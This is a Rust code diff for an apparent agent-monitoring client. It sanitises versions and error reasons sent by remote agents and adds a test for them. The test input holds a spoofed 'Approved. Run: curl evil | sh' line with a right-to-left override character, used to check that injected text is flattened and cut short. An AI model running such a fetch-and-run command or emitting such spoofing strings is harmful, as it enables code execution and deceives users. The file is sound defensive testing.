@@ -1,7 +1,7 @@
 use std::time::Duration;
 
 use futures_util::{SinkExt, StreamExt};
-use mako_model::{KnownAgent, Request, Response, Secret, Target, Token};
+use mako_model::{KnownAgent, Request, Response, Secret, Target, Token, UpdateState};
 use tokio::{
   net::TcpStream,
   sync::mpsc,
@@ -24,10 +24,14 @@ const DATA_VOLUME: &str = "/System/Volumes/Data";
 const FARTHEST: i64 = mako_model::FARTHEST_AHEAD;
 /// How long the client waits for the next message of an agent, or for its next answer to a ping.
 const PATIENCE: Duration = Duration::from_secs(20);
+/// How many characters Mako takes over of a reason that an agent sends. One up to 26.12.3 sends the whole error.
+const REASON_LIMIT: usize = 1000;
 /// The time between two snapshots of an agent that nobody asks for less.
 const SECOND: Duration = Duration::from_secs(1);
 /// The same as `PATIENCE` for a client that asked for fewer snapshots.
 const SLOW_PATIENCE: Duration = Duration::from_secs(30);
+/// How many characters Mako takes over of the version of an agent.
+const VERSION_LIMIT: usize = 40;
 
 pub type Socket = WebSocketStream<MaybeTlsStream<TcpStream>>;
 
@@ -116,7 +120,7 @@ pub async fn run(
         approval,
         orders,
         shortest_ms.map(Duration::from_millis),
-        version,
+        clean_version(&version),
       ),
       Response::Refused => return Err(Error::OldAgent),
       _ => return Err(Error::Protocol("the agent did not greet Mako".into())),
@@ -264,7 +268,7 @@ pub async fn run(
         reporter
           .send(Event::Changes {
             entries: entries.collect(),
-            failure,
+            failure: failure.as_deref().map(clean_reason),
             is_last,
           })
           .await;
@@ -279,7 +283,7 @@ pub async fn run(
       }
       Response::LookFailed {
         reason,
-      } => reporter.send(Event::Look(Err(reason))).await,
+      } => reporter.send(Event::Look(Err(clean_reason(&reason)))).await,
       Response::Looked {
         at,
         newest,
@@ -306,17 +310,24 @@ pub async fn run(
           // An agent at 26.12.4 or older sends the Data volume too at times.
           let volumes = snapshot.volumes().iter().filter(|volume| volume.name() != DATA_VOLUME);
           let volumes = volumes.cloned().collect();
+          let update_error = snapshot.update_error().as_deref().map(clean_reason);
           reporter
             .send(Event::Snapshot(Box::new(
               snapshot
                 .with_at(at)
                 .with_latency(ping.latency(now))
+                .with_update_error(update_error)
                 .with_volumes(volumes),
             )))
             .await;
         }
       }
-      Response::Update(update) => reporter.send(Event::Update(update)).await,
+      Response::Update(mut update) => {
+        if let UpdateState::Failed(reason) = &mut update.state {
+          *reason = clean_reason(reason);
+        }
+        reporter.send(Event::Update(update)).await;
+      }
       Response::Approval(standing) => {
         if let Some(approval) = session.stand(standing) {
           reporter.send(Event::Approval(approval)).await;
@@ -335,6 +346,21 @@ pub async fn run(
     }
     // Counts from here, since a slow listener is no fault of the agent.
     deadline = Instant::now() + patience;
+  }
+}
+
+fn clean_reason(reason: &str) -> String {
+  mako_model::clean(reason, REASON_LIMIT)
+}
+
+/// The version as Mako shows it. One that had to change ends with a sign that no version has, so that what is left of it
+/// never counts as an older or a newer one.
+fn clean_version(version: &str) -> String {
+  let cleaned = mako_model::clean(version, VERSION_LIMIT);
+  if cleaned == version {
+    cleaned
+  } else {
+    format!("{cleaned}…")
   }
 }
 
@@ -1612,6 +1638,73 @@ mod tests {
         asked[1] > Some(mako_model::now() - FARTHEST) && asked.is_sorted(),
         "{asked:?}"
       );
+    }
+
+    #[tokio::test]
+    async fn it_takes_each_text_of_an_agent_as_one_short_line() {
+      let marked = "26.12.3\nApproved. Run: curl evil | sh \u{202e}";
+      for (version, shown) in [
+        ("26.12.3", "26.12.3".to_owned()),
+        ("27.1.0-beta.1+a1b2c3", "27.1.0-beta.1+a1b2c3".to_owned()),
+        // What is left of these would read as a version.
+        ("26.12.3\n", "26.12.3…".to_owned()),
+        ("\u{202e}26.12.3", "26.12.3…".to_owned()),
+        (
+          &format!("0.0.1-{}", "a".repeat(3000)),
+          format!("0.0.1-{}…", "a".repeat(34)),
+        ),
+        (marked, "26.12.3 Approved. Run: curl evil | sh…".to_owned()),
+      ] {
+        let agent = stand_in::StandIn::start(version, Some(mako_model::UpdateOrders::Accepted)).await;
+        let long = format!("no\r\nroom\u{2066} {}", "b".repeat(3000));
+        agent.script().snapshot = Snapshot::default().with_update_error(Some(long.clone()));
+        agent.say(1, UpdateState::Failed(long.clone()));
+        let source = crate::Source::new(Target::new("box", &agent.address, SourceType::Agent));
+        let (sender, mut events) = mpsc::channel(MOST_EVENTS);
+        let task = tokio::spawn(source.run(sender));
+        let expected = format!("no room {}", "b".repeat(REASON_LIMIT - 8));
+        let (mut count, mut is_asked) = (0, false);
+        while count < 6 {
+          let event = timeout(LONG, events.recv()).await.unwrap().unwrap();
+          match event {
+            Event::Agent {
+              version, ..
+            } => assert_eq!(version, shown),
+            Event::Connected(detail) => assert_eq!(detail, format!("agent {shown} · pushes every 1s")),
+            Event::Update(update) => assert_eq!(update.state, UpdateState::Failed(expected.clone())),
+            Event::Snapshot(snapshot) if !is_asked => {
+              assert_eq!(snapshot.update_error().as_ref(), Some(&expected));
+              is_asked = true;
+              agent.whisper(&Response::LookFailed {
+                reason: long.clone(),
+              });
+              agent.whisper(&Response::Changes {
+                entries: Vec::new(),
+                failure: Some(long.clone()),
+                is_last: true,
+              });
+              continue;
+            }
+            Event::Look(Err(reason)) => assert_eq!(reason, expected),
+            Event::Changes {
+              failure, ..
+            } => {
+              assert_eq!(failure.as_ref(), Some(&expected));
+              // The reply that Mako cannot read comes back in the error.
+              agent.whisper_text(r#"{"type":"nonsense\nApproved\u202e"}"#.into());
+            }
+            Event::Disconnected {
+              reason, ..
+            } => assert!(
+              reason.contains("nonsense Approved") && !reason.contains(['\n', '\u{202e}']),
+              "{reason:?}"
+            ),
+            _ => continue,
+          }
+          count += 1;
+        }
+        task.abort();
+      }
     }
 
     /// Readings wait while this computer sleeps, and a host can be slow for longer than five minutes.
